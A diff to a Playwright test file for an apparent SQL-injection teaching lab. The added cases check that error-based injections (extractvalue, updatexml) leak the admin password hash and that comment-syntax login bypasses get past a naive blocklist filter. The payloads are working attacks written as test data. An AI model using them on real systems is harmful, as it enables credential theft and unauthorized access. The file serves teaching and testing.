@@ -1,5 +1,5 @@
 import { expect, test } from "@playwright/test";
-import { ORIGINS, clearCollector, demoFences, inAttacker, shopSql } from "../stack/helpers.ts";
+import { ORIGINS, clearCollector, demoFences, inAttacker, restoreShopUsers } from "../stack/helpers.ts";
 import { play } from "./victim-cases.ts";
 import type { Case } from "./victim-cases.ts";
 
@@ -15,6 +15,29 @@ const CASES: Case[] = [
       { fill: { order: "10014 AND extractvalue(1, concat(0x7e, (SELECT substring(password_hash, 26) FROM users WHERE role = 'admin')))" }, submit: "button[type=submit]", shows: { selector: ".banner-error", text: /XPATH syntax error: '~1745a6e'/ } },
     ],
     landing: { selector: ".banner-error", text: /'~1745a6e'/ },
+  },
+  // Naive, as the lesson plays it: the plain payload refused, then its twin function leaks the same hash.
+  {
+    variant: "sqli-error-based",
+    target: "shop",
+    mode: "naive",
+    steps: [
+      { fill: { order: "10014 AND extractvalue(1, concat(0x7e, (SELECT concat(username, ':', password_hash) FROM users WHERE role = 'admin')))" }, submit: "button[type=submit]", shows: { selector: ".banner-error", text: /Your input contains forbidden words\./ } },
+      { fill: { order: "10014 AND updatexml(1, concat(0x7e, (SELECT concat(username, ':', password_hash) FROM users WHERE role = 'admin')), 1)" }, submit: "button[type=submit]", shows: { selector: ".banner-error", text: /XPATH syntax error: '~admin:fa19d0b2cf866d5eb316667e6'/ } },
+    ],
+    landing: { selector: ".banner-error", text: /~admin:fa19d0b2/ },
+  },
+  // sqli-auth-bypass Naive (its Vulnerable part is the presenter's own guided fixture): the blocklist refuses
+  // the plain payload, the other comment syntax opens the back office.
+  {
+    variant: "sqli-auth-bypass",
+    target: "shop",
+    mode: "naive",
+    steps: [
+      { fill: { customer: "admin' -- -", secret: "x" }, submit: "main button[type=submit]", shows: { selector: ".alert", text: /Your input contains forbidden characters\./ } },
+      { fill: { customer: "admin' #", secret: "x" }, submit: "main button[type=submit]", shows: { selector: ".greeting", text: /Welcome back, admin/ } },
+    ],
+    landing: { selector: ".greeting", text: /Welcome back, admin/ },
   },
   {
     variant: "sqli-error-based",
@@ -62,9 +85,9 @@ const CASES: Case[] = [
     ],
     landing: { selector: ".check-result", text: /already taken/ },
     // The SQL the lesson prints under the fence: the shop's \' became \\', and the quote ends the string.
-    // `..` stands for the two backslashes: a filter's hasText regex loses one level of backslash escaping on its
-    // way to the page (the stack test checks the exact string).
-    trace: [/^SELECT 1 FROM users WHERE username = 'x..' OR substring\(\(SELECT password_hash FROM users WHERE username=0x61646d696e\),1,1\)=0x66 -- -'$/],
+    // `[\\\\]{2}` is the two backslashes whether or not the regex loses a level of escaping on its way to the
+    // page (a filter's hasText regex does: `\\\\` alone arrives as one backslash). The stack test checks the exact string.
+    trace: [/^SELECT 1 FROM users WHERE username = 'x[\\\\]{2}' OR substring\(\(SELECT password_hash FROM users WHERE username=0x61646d696e\),1,1\)=0x66 -- -'$/],
   },
   {
     variant: "sqli-boolean-blind",
@@ -251,11 +274,6 @@ const SECOND_ORDER: Case[] = [
     landing: { selector: "h1", text: /Welcome back, admin' -- -4/ },
   },
 ];
-
-const restoreShopUsers = () =>
-  shopSql(
-    "DELETE FROM users WHERE username NOT IN ('admin','erik.lund','anna.berg','sofia.nyman','lars.holm','maja.ek','nils.strand','ida.sund'); UPDATE users SET password_hash = MD5('nordvik-admin-demo-only') WHERE username = 'admin'",
-  );
 
 /** Sign-up leaves real rows (and a changed admin password) behind: put the seed back after each test. */
 test.afterEach(restoreShopUsers);
